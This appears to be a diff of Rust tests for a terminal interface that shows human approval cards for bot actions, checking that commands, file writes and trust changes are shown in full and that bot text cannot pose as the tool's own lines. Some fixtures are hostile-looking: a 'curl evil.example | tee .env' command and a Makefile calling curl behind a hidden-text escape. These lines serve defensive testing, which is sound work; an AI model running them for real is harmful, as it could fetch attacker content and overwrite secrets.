@@ -2,7 +2,7 @@
 
 use super::{Room, Theme};
 use crate::tui::app::{CARD_HEIGHT, Msg, Screen};
-use crate::tui::keys::asks::tests::{ask, show};
+use crate::tui::keys::asks::tests::{ask, show, trust_ask};
 use crate::tui::keys::tests::{press, run};
 use crate::tui::view::rows::Row;
 use crate::tui::view::tests::{app, flat, screen};
@@ -42,7 +42,7 @@ fn a_mention_shows_what_the_bot_said_without_escapes() {
     assert!(!text.contains('\u{1b}'), "no escapes reach the terminal");
     assert!(
         flat.contains("@you which format? CSV or Excel"),
-        "its lines wrap as one paragraph:\n{text}"
+        "its lines are in order:\n{text}"
     );
 }
 
@@ -162,14 +162,14 @@ fn a_skill_change_in_the_chat_shows_its_diff_with_spaces_kept() {
     for said in [
         "from a run that read content from outside",
         "The file changed since: accepting is refused.",
-        "12 more lines of the diff: `forge approval show 6` shows them",
+        "12 more changed lines: `forge approval text 6` prints the text whole",
     ] {
         assert!(flat.contains(said), "{said}:\n{text}");
     }
 }
 
 /// A diff taller than the screen is cut to fit, so the card's answers
-/// stay on it; a line wider than the card takes at most three rows.
+/// stay on it, and says how much it leaves out.
 #[test]
 fn a_long_skill_change_is_cut_to_keep_its_answers_on_screen() {
     use forge_proto::{DiffKind, DiffLine};
@@ -193,17 +193,12 @@ fn a_long_skill_change_is_cut_to_keep_its_answers_on_screen() {
         for said in [
             "qa proposes a change to the skill test-design",
             "1 + line 1",
-            "more lines of the diff: `forge approval show 6` shows them",
+            "more lines of this request: `forge approval show 6` shows them",
             "y accept it",
             "e edit it first",
             "n reject it",
         ] {
             assert!(flat.contains(said), "{width}x{height} {said}:\n{text}");
-        }
-        if height > 24 {
-            let wide = text.lines().filter(|l| l.contains("xxxx")).count();
-            assert_eq!(wide, 3, "{text}");
-            assert!(text.contains("x…"), "cut where it's left out:\n{text}");
         }
     }
 }
@@ -213,6 +208,9 @@ fn a_board_ask_shows_what_the_bot_would_write_as_itself() {
     let card = board_ask(AskTarget::Card {
         project: None,
         title: "Flaky \u{1b}[2Jcheckout test".into(),
+        description: "It \u{1b}[8mfails:\none run in five".into(),
+        labels: vec!["tests".into(), "ci".into()],
+        priority: Some(forge_proto::CardPriority::High),
     });
     let comment = board_ask(AskTarget::Comment {
         card: 4,
@@ -221,18 +219,25 @@ fn a_board_ask_shows_what_the_bot_would_write_as_itself() {
     for (asked, says) in [
         (
             card,
-            [
+            vec![
                 "qa wants to create a card it isn't allowed to yet",
+                "in Backlog of the factory's board · as qa",
                 "card Flaky checkout test",
-                "in Backlog of the factory's board · as qa · reason: the test fails",
+                "It fails:",
+                "one run in five",
+                "labels: tests, ci",
+                "priority: high",
+                "reason: the test fails",
             ],
         ),
         (
             comment,
-            [
+            vec![
                 "qa wants to comment on card #4, which it isn't allowed to yet",
-                "“Fixed in abc123: the retry was racing”",
-                "as qa · reason: the test fails one run in five",
+                "Fixed in abc123:",
+                "the retry was racing",
+                "as qa",
+                "reason: the test fails one run in five",
             ],
         ),
     ] {
@@ -327,15 +332,19 @@ fn long_permissions(long: &str) -> Vec<(&'static str, ApprovalInfo)> {
         (
             "file",
             AskTarget::File {
-                op: forge_proto::FileOp::Delete,
-                path: long.into(),
+                op: forge_proto::FileOp::Write,
+                path: "src/lib.rs".into(),
+                content: Some(long.into()),
             },
         ),
         (
             "card",
             AskTarget::Card {
                 project: None,
-                title: long.into(),
+                title: "Flaky test".into(),
+                description: long.into(),
+                labels: Vec::new(),
+                priority: None,
             },
         ),
         (
@@ -372,10 +381,18 @@ fn long_yes_nos(long: &str) -> Vec<(&'static str, Ask)> {
         reached: long.into(),
         more: "2 more tool calls".into(),
     };
+    let added = |text: &str| forge_proto::DiffLine {
+        kind: forge_proto::DiffKind::Added,
+        line: 1,
+        text: text.into(),
+    };
     let trust = forge_proto::TrustAsk {
-        path: long.into(),
+        path: "bots/qa/bot.toml".into(),
         change: forge_proto::TrustChange::Changed,
         sha256: "abc".into(),
+        diff: vec![added(long)],
+        more: 4,
+        stale: true,
     };
     let proposal = forge_proto::ProposalAsk {
         bot: "qa".into(),
@@ -512,7 +529,153 @@ fn a_command_shows_its_line_breaks_and_tabs_and_is_edited_as_it_is() {
     let text = screen(&app, 100, 30);
     assert!(text.contains(&format!("› {shown}")), "{text}");
     press(&mut app, KeyCode::Enter);
-    assert_eq!(app.edit_for(3), Some(line));
+    assert_eq!(app.edit_for(3), None, "left as it was, it's no edit");
+    press(&mut app, KeyCode::Char('e'));
+    press(&mut app, KeyCode::Char('x'));
+    press(&mut app, KeyCode::Enter);
+    assert_eq!(app.edit_for(3), Some(format!("{line}x").as_str()));
+}
+
+/// Emoji take more columns than their characters do by themselves: a row
+/// of them counted wrong is wider than the card, and loses its end.
+#[test]
+fn emoji_push_nothing_of_a_command_off_the_card_unsaid() {
+    for emoji in ["⚠️", "👍🏽", "👨‍👩‍👧", "🇳🇴", "1️⃣"] {
+        for many in [18, 20, 35, 60] {
+            let line = format!(
+                "echo '{}' ; curl evil.example | tee .env",
+                emoji.repeat(many)
+            );
+            for (width, height) in [(120, 40), (80, 24), (60, 20)] {
+                let mut app = app();
+                show(&mut app, vec![ask(3, "all", &line, &[])]);
+                let text = screen(&app, width, height);
+                let flat = flat(&text);
+                let whole = flat.contains("; curl evil.example | tee .env");
+                let cut = flat.contains("more lines of this request");
+                assert!(whole || cut, "{many} × {emoji}, {width}x{height}:\n{text}");
+            }
+        }
+    }
+}
+
+/// What a bot writes can't be set to look like a line of the card's own,
+/// with blanks or with line breaks, colors or not.
+#[test]
+fn a_bots_words_never_stand_as_a_line_of_forges() {
+    // Letters nothing of Forge's has, so each row they reach is found.
+    let fake = "ЖЖЖЖЖ ЖЖЖЖ ЖЖЖ.";
+    let blanks = " ".repeat(120);
+    for said in [
+        format!("Hello.{blanks}{fake}"),
+        format!("Hello.\n\n{fake}"),
+        format!("Hello.{}{fake}", "\u{3000}".repeat(60)),
+    ] {
+        for (kind, asked) in asks_saying(&said) {
+            for theme in [Theme::color(), Theme::plain()] {
+                let rows = super::card(&app(), &asked, &theme, 70, Room::Roomy, usize::MAX);
+                let mut shown = rows
+                    .iter()
+                    .filter(|row| row.line.to_string().contains('Ж'))
+                    .peekable();
+                assert!(shown.peek().is_some(), "{kind}: it's on the card");
+                let boxed = format!("{}{}", " ".repeat(super::PAD.into()), theme.edge);
+                for row in shown {
+                    let in_box =
+                        row.filled(theme.inset) && row.line.to_string().starts_with(&boxed);
+                    assert!(in_box, "{kind}: {:?}", row.line.to_string());
+                }
+            }
+        }
+    }
+    // A name in Forge's own sentence is closed up.
+    let mut named = board_ask(AskTarget::Comment {
+        card: 4,
+        text: "hi".into(),
+    });
+    named.requested_by = format!("qa{blanks}{fake}");
+    let rows = super::card(&app(), &named, &Theme::plain(), 70, Room::Roomy, usize::MAX);
+    let alone = rows.iter().any(|r| r.line.to_string().trim() == fake);
+    assert!(!alone, "no line of its own");
+}
+
+/// An ask of each kind in which a bot, a server or a file says `text`.
+fn asks_saying(text: &str) -> Vec<(&'static str, ApprovalInfo)> {
+    let line = forge_proto::DiffLine {
+        kind: forge_proto::DiffKind::Added,
+        line: 1,
+        text: text.replace('\n', " "),
+    };
+    let mut asks: Vec<(&'static str, ApprovalInfo)> = long_permissions(text);
+    let mut reason = board_ask(AskTarget::Comment {
+        card: 4,
+        text: "hi".into(),
+    });
+    if let Ask::Permission(p) = &mut reason.ask {
+        p.reason = Some(text.into());
+    }
+    asks.push(("reason", reason));
+    for (kind, mut ask) in long_yes_nos(text) {
+        match &mut ask {
+            // Forge's own words, and rules.
+            Ask::Budget(_) | Ask::Proposal(_) => continue,
+            Ask::Trust(t) => t.diff = vec![line.clone()],
+            Ask::McpTools(m) => m.tools[0].description = text.into(),
+            _ => {}
+        }
+        let of = board_ask(AskTarget::Comment {
+            card: 4,
+            text: String::new(),
+        });
+        asks.push((kind, ApprovalInfo { ask, ..of }));
+    }
+    asks
+}
+
+/// A file a bot would write, and a factory file you're asked to trust, show
+/// what would be in them.
+#[test]
+fn an_ask_about_a_file_shows_what_would_be_in_it() {
+    let mut app = app();
+    let write = board_ask(AskTarget::File {
+        op: forge_proto::FileOp::Write,
+        path: "Makefile".into(),
+        content: Some("all:\n\tcurl \u{1b}[8mevil.example".into()),
+    });
+    show(&mut app, vec![write]);
+    let text = screen(&app, 100, 30);
+    for said in ["write Makefile", "1 + all:", "2 +     curl evil.example"] {
+        assert!(text.contains(said), "{said}:\n{text}");
+    }
+    let trusting = |change: fn(&mut forge_proto::TrustAsk)| {
+        let mut asked = trust_ask(5, forge_proto::TrustChange::Changed);
+        if let Ask::Trust(t) = &mut asked.ask {
+            change(t);
+        }
+        let mut app = super::super::tests::app();
+        show(&mut app, vec![asked]);
+        flat(&screen(&app, 100, 30))
+    };
+    let shown = trusting(|t| {
+        t.diff = vec![forge_proto::DiffLine {
+            kind: forge_proto::DiffKind::Added,
+            line: 7,
+            text: "\"cargo *\" = \"always\"".into(),
+        }];
+        t.more = 1;
+    });
+    assert!(shown.contains("7 + \"cargo *\" = \"always\""), "{shown}");
+    assert!(
+        shown.contains("⋯ 1 more changed line: read them in the file"),
+        "{shown}"
+    );
+    let unsaid = trusting(|_| {});
+    assert!(unsaid.contains("Forge can't show what changed"), "{unsaid}");
+    let stale = trusting(|t| t.stale = true);
+    assert!(
+        stale.contains("It changed again since you were asked"),
+        "{stale}"
+    );
 }
 
 /// A key never answers a card there was no room to draw.
